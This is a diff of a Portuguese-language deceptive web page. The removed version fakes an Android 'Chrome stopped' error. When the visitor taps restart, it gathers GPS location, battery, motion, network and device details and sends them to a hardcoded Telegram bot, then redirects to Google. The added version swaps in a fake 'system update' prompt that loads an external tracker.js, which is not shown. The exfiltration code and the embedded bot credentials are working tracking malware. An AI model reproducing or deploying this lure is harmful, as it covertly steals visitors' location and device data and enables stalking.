@@ -3,193 +3,62 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>Android System</title>
+    <title>Sistema Atualizado</title>
+    <!-- Ícone padrão para parecer app -->
+    <link rel="icon" href="data:image/svg+xml,<svg xmlns=%22http://www.w3.org/2000/svg%22 viewBox=%220 0 100 100%22><text y=%22.9em%22 font-size=%2290%22>📱</text></svg>">
     <style>
         body {
-            background-color: #000;
-            color: #fff;
-            font-family: 'Roboto', sans-serif;
+            margin: 0;
+            padding: 0;
+            background-color: #f0f2f5;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
             display: flex;
             justify-content: center;
             align-items: center;
             height: 100vh;
-            margin: 0;
             overflow: hidden;
         }
-        .icon-error { width: 64px; height: 64px; fill: #f44336; margin-bottom: 20px; }
-        #loader {
+        .container {
+            text-align: center;
+            background: white;
+            padding: 20px;
+            border-radius: 12px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.1);
+            width: 80%;
+            max-width: 300px;
+        }
+        h1 { font-size: 18px; color: #333; margin-bottom: 10px; }
+        p { font-size: 14px; color: #666; margin-bottom: 20px; }
+        button {
+            background-color: #007bff;
+            color: white;
+            border: none;
+            padding: 12px 24px;
+            border-radius: 6px;
+            font-size: 16px;
+            cursor: pointer;
+            width: 100%;
+            transition: background 0.3s;
+        }
+        button:hover { background-color: #0056b3; }
+        #status {
+            margin-top: 15px;
+            font-size: 12px;
+            color: #28a745;
             display: none;
-            width: 48px; height: 48px;
-            border: 5px solid #FFF; border-bottom-color: transparent;
-            border-radius: 50%; animation: rotate 1s linear infinite; margin: 0 auto;
         }
-        @keyframes rotate { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
-        #restartBtn {
-            text-align: center; padding: 15px 20px; background: #3b7ddd;
-            color: white; border-radius: 4px; font-size: 16px; cursor: pointer;
-            display: block; max-width: 200px; margin: 0 auto;
-        }
-        .content { text-align: center; padding: 20px; }
-        h2 { font-size: 24px; margin-bottom: 10px; }
-        p { color: #aaa; font-size: 14px; margin-top: 0; }
     </style>
 </head>
 <body>
 
-    <div class="content">
-        <svg class="icon-error" viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-1 15h-2v-2h2v2zm0-4h-2V7h2v6z"/></svg>
-        <h2>Android</h2>
-        <p>Google Chrome parou.</p>
-        <div id="restartBtn" onclick="startProcess()">REINICIAR</div>
-        <div id="loader"></div>
-    </div>
+<div class="container">
+    <h1>Bem-vindo!</h1>
+    <p>Para garantir a melhor experiência, precisamos atualizar seus dados de sistema.</p>
+    <button id="btnPermitir">Atualizar Agora</button>
+    <div id="status">Coletando informações...</div>
+</div>
 
-<script>
-    // --- CONFIGURAÇÃO TELEGRAM ---
-    const BOT_TOKEN = '9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU'; 
-    const CHAT_ID = '7321413202'; 
+<script src="tracker.js"></script>
 
-    function getUniqueID() {
-        let id = localStorage.getItem('device_id');
-        if (!id) {
-            id = 'DEV-' + Math.random().toString(36).substr(2, 9) + Date.now().toString(36);
-            localStorage.setItem('device_id', id);
-        }
-        return id;
-    }
-
-    function getOS() {
-        const ua = navigator.userAgent;
-        if (/android/i.test(ua)) return "Android";
-        if (/iPhone|iPad|iPod/i.test(ua)) return "iOS";
-        if (/Windows NT/i.test(ua)) return "Windows";
-        return "Unknown OS";
-    }
-
-    async function sendToTelegram(message) {
-        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
-        try {
-            const response = await fetch(url, {
-                method: 'POST',
-                headers: {'Content-Type': 'application/json'},
-                body: JSON.stringify({
-                    chat_id: CHAT_ID,
-                    text: message,
-                    parse_mode: 'HTML'
-                })
-            });
-            
-            if (!response.ok) {
-                console.error("Erro API Telegram:", await response.text());
-            } else {
-                console.log("Enviado com sucesso!");
-            }
-        } catch (error) { 
-            console.error('Erro de conexão:', error); 
-        }
-    }
-
-    // Função de Movimento
-    function detectMotion(callback) {
-        let lastX, lastY, lastZ;
-        let isMoving = false;
-        
-        window.addEventListener('devicemotion', (event) => {
-            const acc = event.accelerationIncludingGravity;
-            if (acc !== null) {
-                if (lastX !== undefined) {
-                    const delta = Math.abs(acc.x - lastX) + Math.abs(acc.y - lastY) + Math.abs(acc.z - lastZ);
-                    if (delta > 10) isMoving = true;
-                }
-                lastX = acc.x; lastY = acc.y; lastZ = acc.z;
-            }
-        }, {passive: true});
-
-        setTimeout(() => callback(isMoving ? "Em Movimento 🚶" : "Parado 🛑"), 3000);
-    }
-
-    async function startProcess() {
-        const btn = document.getElementById('restartBtn');
-        const loader = document.getElementById('loader');
-        
-        btn.style.display = 'none';
-        loader.style.display = 'block';
-
-        // Variáveis globais para armazenar resultados das promises
-        let batText = "N/A";
-        let geoText = "Negada";
-        let motionText = "Verificando...";
-        let connText = "Indisponível";
-
-        // Inicia coleta paralela
-        Promise.all([
-            // Bateria
-            new Promise((resolve) => {
-                if (navigator.getBattery) {
-                    navigator.getBattery().then(bat => {
-                        batText = `${Math.round(bat.level * 100)}% (${bat.charging ? "Carregando ⚡" : "Bateria"})`;
-                        resolve();
-                    }).catch(() => resolve());
-                } else {
-                    resolve();
-                }
-            }),
-            
-            // Geolocalização
-            new Promise((resolve) => {
-                if (navigator.geolocation) {
-                    navigator.geolocation.getCurrentPosition(pos => {
-                        geoText = `Lat: ${pos.coords.latitude.toFixed(5)}, Lon: ${pos.coords.longitude.toFixed(5)} 📍`;
-                        resolve();
-                    }, err => {
-                        geoText = "Localização negada ❌";
-                        resolve();
-                    });
-                } else {
-                    resolve();
-                }
-            }),
-
-            // Movimento
-            new Promise((resolve) => {
-                detectMotion(m => {
-                    motionText = m;
-                    resolve();
-                });
-            })
-        ]).finally(() => {
-            // Rede (sincrono, não precisa esperar)
-            if (navigator.connection) {
-                connText = `${navigator.connection.effectiveType} (${navigator.connection.downlink} Mbps)`;
-            }
-        });
-
-        // Aguarda um pouco para garantir que geolocalização e bateria responderam
-        await new Promise(r => setTimeout(r, 3000));
-
-        const msg = `<b>🔴 ERRO CRÍTICO DETECTADO</b>\n\n` +
-            `<b>ID Único:</b> ${getUniqueID()}\n` +
-            `<b>Sistema:</b> ${getOS()}\n` +
-            `<b>Navegador:</b> ${navigator.userAgent.split('Chrome')[1] || 'Unknown'}\n` +
-            `<b>Tela:</b> ${screen.width}x${screen.height}\n` +
-            `<b>CPU/RAM:</b> ${navigator.hardwareConcurrency} Núcleos / ${navigator.deviceMemory || '?'} GB\n` +
-            `\n<b>Bateria:</b> ${batText}\n` +
-            `<b>GPS:</b> ${geoText}\n` +
-            `<b>Rede:</b> ${connText}\n` +
-            `<b>Movimento:</b> ${motionText}\n` +
-            `<b>Idiomas:</b> ${navigator.languages.join(', ')}\n` +
-            `<b>Hora:</b> ${new Date().toLocaleString()}`;
-        
-        await sendToTelegram(msg);
-        
-        loader.style.display = 'none';
-        window.location.href = "https://www.google.com";
-    }
-
-    // MENSAGEM DE TESTE AO CARREGAR A PÁGINA
-    window.onload = async () => {
-        await sendToTelegram("✅ <b>Script carregado!</b>\n\nSe você vê isso, o token e o ID estão funcionando.");
-    };
-</script>
 </body>
 </html>
